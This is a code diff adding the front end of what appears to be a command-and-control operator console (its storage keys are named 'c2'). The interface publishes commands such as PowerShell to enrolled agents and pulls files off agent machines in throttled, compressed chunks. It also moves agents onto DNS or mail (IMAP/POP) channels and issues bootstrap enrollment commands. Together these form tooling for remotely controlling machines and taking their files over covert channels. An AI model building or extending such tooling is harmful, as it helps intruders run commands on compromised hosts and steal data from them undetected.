+    row.appendChild(actions);
+    row.addEventListener("click", () => openTopic(topic.topic));
+    body.appendChild(row);
+  }
+  $("topics-meta").textContent = state.topics.length + " topics";
+  $("topics-empty").style.display = state.topics.length ? "none" : "block";
+}
+
+async function openTopic(topic) {
+  const body = el("div");
+  body.appendChild(el("div", { class: "section-label", text: "Publish" }));
+  const topicInput = el("input", { class: "input", value: topic });
+  body.appendChild(el("div", { class: "field" }, [el("label", { text: "Topic" }), topicInput]));
+
+  let mode = "cmd";
+  const seg = el("div", { class: "segmented" });
+  const cmdBtn = el("button", { class: "on", text: "Command" });
+  const jsonBtn = el("button", { text: "JSON" });
+  cmdBtn.onclick = () => { mode = "cmd"; cmdBtn.classList.add("on"); jsonBtn.classList.remove("on"); };
+  jsonBtn.onclick = () => { mode = "json"; jsonBtn.classList.add("on"); cmdBtn.classList.remove("on"); };
+  seg.append(cmdBtn, jsonBtn);
+  body.appendChild(seg);
+
+  const payload = el("textarea", { class: "input", placeholder: "Write-Output ('hello')", style: "margin-top:8px" });
+  body.appendChild(payload);
+  const publish = el("button", { class: "btn primary", text: "Publish message", style: "margin-top:8px" });
+  body.appendChild(publish);
+
+  body.appendChild(el("div", { class: "section-label", text: "Messages" }));
+  const list = el("div", { class: "muted", text: "loading…" });
+  body.appendChild(list);
+
+  async function loadMessages(name) {
+    if (!name) { list.textContent = "Enter a topic name."; return; }
+    try {
+      const data = await api("/api/topics/" + encodeURIComponent(name) + "/messages");
+      list.replaceChildren();
+      const messages = data.messages || [];
+      if (!messages.length) { list.textContent = "No messages yet."; return; }
+      for (const message of messages.slice().reverse()) {
+        const item = el("div", {
+          style: "border:1px solid var(--border);border-radius:6px;padding:10px 12px;margin-bottom:8px;background:var(--surface-2)",
+        });
+        const head = el("div", { style: "display:flex;gap:8px;align-items:center;margin-bottom:6px" });
+        head.appendChild(el("span", { class: "cell-id", text: "#" + message.seq }));
+        head.appendChild(el("span", { class: "subtle", text: timeText(message.createdAt) }));
+        item.appendChild(head);
+        item.appendChild(el("div", {
+          class: "mono",
+          text: message.payload,
+          style: "white-space:pre-wrap;word-break:break-word",
+        }));
+        const acks = el("div", { style: "margin-top:8px;display:flex;flex-wrap:wrap;gap:6px" });
+        for (const ack of message.acks || []) {
+          let result = null;
+          try { result = JSON.parse(ack.result); } catch (error) { result = null; }
+          const stateText = result && result.state ? result.state : "-";
+          const kind = (stateText === "done" || stateText === "received") ? "ok" : ((stateText === "error" || stateText === "timeout") ? "err" : "");
+          acks.appendChild(el("span", { class: "pill " + kind, text: ack.agent + " · " + stateText }));
+        }
+        if (!(message.acks || []).length) acks.appendChild(el("span", { class: "subtle", text: "no acknowledgements yet" }));
+        item.appendChild(acks);
+        list.appendChild(item);
+      }
+    } catch (error) {
+      list.textContent = "Could not load messages: " + error.message;
+    }
+  }
+
+  publish.onclick = async () => {
+    const text = payload.value.trim();
+    if (!text) return;
+    try {
+      const request = mode === "cmd" ? { cmd: text } : { payload: JSON.parse(text) };
+      const result = await api("/api/topics/" + encodeURIComponent(topicInput.value.trim()) + "/publish", {
+        method: "POST",
+        body: JSON.stringify(request),
+      });
+      toast("published " + result.topic + "#" + result.seq, "ok");
+      payload.value = "";
+      refreshTopics();
+      loadMessages(topicInput.value.trim());
+    } catch (error) {
+      toast("Publish failed: " + error.message, "err");
+    }
+  };
+
+  loadMessages(topic);
+
+  openDrawer("Topic · " + topic, "durable message log", body, [
+    el("button", { class: "btn", text: "Refresh", onclick: () => { loadMessages(topicInput.value.trim()); refreshTopics(); } }),
+    el("button", { class: "btn", text: "Close", onclick: closeDrawer }),
+  ]);
+}
+
+$("topics-publish").onclick = () => openTopic("broadcast");
+
+
+function downloadStatePill(name) {
+  const kind = name === "done" ? "ok" : (name === "error" ? "err" : (name === "receiving" ? "warn" : ""));
+  return el("span", { class: "pill " + kind, text: name });
+}
+
+function renderDownloads() {
+  const body = $("downloads-table").querySelector("tbody");
+  body.replaceChildren();
+  const items = state.downloads.slice().reverse();
+  for (const item of items) {
+    const row = el("tr");
+    cell(row, String(item.id), { class: "cell-id right" });
+    cell(row, item.agent);
+    cell(row, item.name, { sub: item.path });
+    cell(row, "").appendChild(downloadStatePill(item.state));
+    const progressCell = el("td");
+    const pct = item.state === "done" ? 100 : (item.chunksTotal ? Math.round((item.chunksReceived / item.chunksTotal) * 100) : 0);
+    const bar = el("div", { class: "progress" });
+    bar.appendChild(el("i", { style: "width:" + pct + "%" }));
+    progressCell.appendChild(bar);
+    progressCell.appendChild(el("span", { class: "cell-sub nu", text: pct + "% · " + item.chunksReceived + "/" + item.chunksTotal }));
+    row.appendChild(progressCell);
+    cell(row, formatBytes(item.originalSize), { class: "right nu" });
+    cell(row, item.savedPath || item.error || "—", { class: item.error ? "err" : "" });
+    body.appendChild(row);
+  }
+  $("downloads-meta").textContent = state.downloads.length + " transfers";
+  $("downloads-empty").style.display = state.downloads.length ? "none" : "block";
+}
+
+$("downloads-new").onclick = () => {
+  const body = el("div");
+  const agentSelect = el("select", { class: "input" });
+  for (const agent of state.agents) {
+    agentSelect.appendChild(el("option", {
+      value: agent.id,
+      text: agent.id + (agent.online ? "" : " (offline)"),
+    }));
+  }
+  body.appendChild(el("div", { class: "field" }, [el("label", { text: "Agent" }), agentSelect]));
+  const path = el("input", { class: "input", placeholder: "C:\\path\\to\\file" });
+  body.appendChild(el("div", { class: "field" }, [el("label", { text: "File path on the agent" }), path]));
+
+  body.appendChild(el("div", { class: "section-label", text: "Advanced" }));
+  const chunk = el("input", { class: "input", value: "4096" });
+  const interval = el("input", { class: "input", value: "100" });
+  const windowMs = el("input", { class: "input", value: "0" });
+  const level = el("input", { class: "input", value: "19" });
+  const row = el("div", { class: "field-row" });
+  row.append(
+    el("div", { class: "field" }, [el("label", { text: "Chunk bytes" }), chunk]),
+    el("div", { class: "field" }, [el("label", { text: "Interval ms" }), interval]),
+    el("div", { class: "field" }, [el("label", { text: "Window ms" }), windowMs]),
+    el("div", { class: "field" }, [el("label", { text: "zstd level" }), level])
+  );
+  body.appendChild(row);
+
+  openDrawer("New transfer", "pulls a file from the agent into the downloads directory", body, [
+    el("button", { class: "btn", text: "Cancel", onclick: closeDrawer }),
+    el("button", {
+      class: "btn primary", text: "Start", onclick: async () => {
+        if (!agentSelect.value || !path.value.trim()) { toast("Agent and path are required"); return; }
+        try {
+          const job = await api("/api/downloads", {
+            method: "POST",
+            body: JSON.stringify({
+              agent: agentSelect.value,
+              path: path.value.trim(),
+              chunkSize: Number(chunk.value) || 4096,
+              intervalMs: Number(interval.value) || 0,
+              windowMs: Number(windowMs.value) || 0,
+              compressLevel: Number(level.value) || 19,
+            }),
+          });
+          toast("transfer " + job.id + " started", "ok");
+          closeDrawer();
+          refreshDownloads();
+        } catch (error) {
+          toast("Transfer failed: " + error.message, "err");
+        }
+      },
+    }),
+  ]);
+};
+
+
+function renderProvisioning() {
+  const body = $("prov-table").querySelector("tbody");
+  body.replaceChildren();
+  for (const row of state.provisioning) {
+    const tr = el("tr");
+    cell(tr, row.agent, { class: "cell-id" });
+    cell(tr, "").appendChild(transportPill(row.transport));
+    cell(tr, row.configured ? "configured" : "pending");
+    cell(tr, timeText(row.updatedAt));
+    const actions = el("td", { class: "row-actions" });
+    actions.appendChild(el("button", { class: "btn", text: "Change", onclick: () => openProvision(row) }));
+    tr.appendChild(actions);
+    body.appendChild(tr);
+  }
+}
+
+function renderSessions() {
+  const body = $("sessions-table").querySelector("tbody");
+  body.replaceChildren();
+  for (const session of state.sessions) {
+    const tr = el("tr");
+    cell(tr, session.agent, { class: "cell-id" });
+    cell(tr, String(session.machine || "").replace("|", " · "));
+    cell(tr, timeText(session.expiresAt));
+    const actions = el("td", { class: "row-actions" });
+    actions.appendChild(el("button", {
+      class: "btn", text: "Revoke", onclick: async () => {
+        try {
+          await api("/api/agents/" + encodeURIComponent(session.agent) + "/revoke", { method: "POST", body: JSON.stringify({}) });
+          toast(session.agent + ": identity revoked", "ok");
+          refreshProvisioning();
+        } catch (error) { toast(error.message, "err"); }
+      },
+    }));
+    tr.appendChild(actions);
+    body.appendChild(tr);
+  }
+  $("sessions-empty").style.display = state.sessions.length ? "none" : "";
+}
+
+let enrollmentCommands = { windows: "", linux: "", plain: "" };
+$("enroll-mode").onclick = (event) => {
+  const button = event.target.closest("button[data-mode]");
+  if (!button) return;
+  for (const option of $("enroll-mode").querySelectorAll("button")) option.className = "";
+  button.className = "on";
+  $("enroll-command").textContent = enrollmentCommands[button.dataset.mode] || "";
+};
+$("enroll-new").onclick = async () => {
+  try {
+    const result = await api("/api/enrollments", { method: "POST", body: JSON.stringify({}) });
+    enrollmentCommands = {
+      windows: result.bootstrapWindows || result.command,
+      linux: result.bootstrapLinux || result.command,
+      plain: result.command,
+    };
+    $("enroll-command").textContent = enrollmentCommands.windows;
+    $("enroll-note").textContent = "token expires in " + result.ttl + "s · single use";
+    $("enroll-token").style.display = "";
+    toast("New agent command ready", "ok");
+  } catch (error) { toast(error.message, "err"); }
+};
+$("enroll-copy").onclick = async () => {
+  try {
+    await navigator.clipboard.writeText($("enroll-command").textContent);
+    toast("Command copied", "ok");
+  } catch (error) { toast("Copy failed: " + error.message, "err"); }
+};
+
+function openProvision(row) {
+  const body = el("div");
+  const select = el("select", { class: "input" });
+  const options = [["ws", "WebSocket"], ["poll", "Pull"], ["dns", "DNS"], ["mail-imap", "Mail (IMAP)"], ["mail-pop", "Mail (POP)"]];
+  for (const option of options) {
+    const node = el("option", { value: option[0], text: option[1] });
+    if (row.transport === option[0]) node.selected = true;
+    select.appendChild(node);
+  }
+  body.appendChild(el("div", { class: "field" }, [el("label", { text: "Transport for " + row.agent }), select]));
+  body.appendChild(el("p", { class: "muted", text: "A live agent switches immediately; an offline one picks it up on its next connection." }));
+  openDrawer("Provisioning · " + row.agent, "currently " + row.transport, body, [
+    el("button", { class: "btn", text: "Cancel", onclick: closeDrawer }),
+    el("button", {
+      class: "btn primary", text: "Apply", onclick: async () => {
+        try {
+          const result = await api("/api/agents/" + encodeURIComponent(row.agent) + "/reconfigure", {
+            method: "POST",
+            body: JSON.stringify({ transport: select.value }),
+          });
+          toast(row.agent + ": " + result.transport + (result.pushed ? " (pushed)" : " (stored)"), "ok");
+          closeDrawer();
+          refreshProvisioning();
+        } catch (error) {
+          toast("Change failed: " + error.message, "err");
+        }
+      },
+    }),
+  ]);
+}
+
+
+$("settings-token").value = state.token;
+$("settings-save").onclick = async () => {
+  const token = $("settings-token").value.trim();
+  if (!token) return;
+  state.token = token;
+  try {
+    await api("/api/health");
+    localStorage.setItem("c2.token", token);
+    toast("Token saved", "ok");
+    refreshAll();
+  } catch (error) {
+    toast("Token rejected", "err");
+  }
+};
+$("settings-clear").onclick = () => $("logout").click();
+
+
+document.addEventListener("keydown", (event) => {
+  if (event.key === "Escape") closeDrawer();
+  const typing = document.activeElement && ["INPUT", "TEXTAREA", "SELECT"].indexOf(document.activeElement.tagName) !== -1;
+  if (event.key === "/" && !typing) { event.preventDefault(); $("search").focus(); }
+  if (event.key === "r" && !typing && !event.metaKey && !event.ctrlKey && !event.altKey) refreshAll();
+});
+
+
+const savedTheme = localStorage.getItem("c2.theme");
+if (savedTheme) document.documentElement.dataset.theme = savedTheme;
+
+if (!state.token) {
+  showGate();
+} else {
+  hideGate();
+  api("/api/health")
+    .then(() => { setConnection(true); refreshAll(); route(); })
+    .catch(() => { setConnection(false); showGate(); });
+  route();
+}
+</script>
+</body>
+</html>
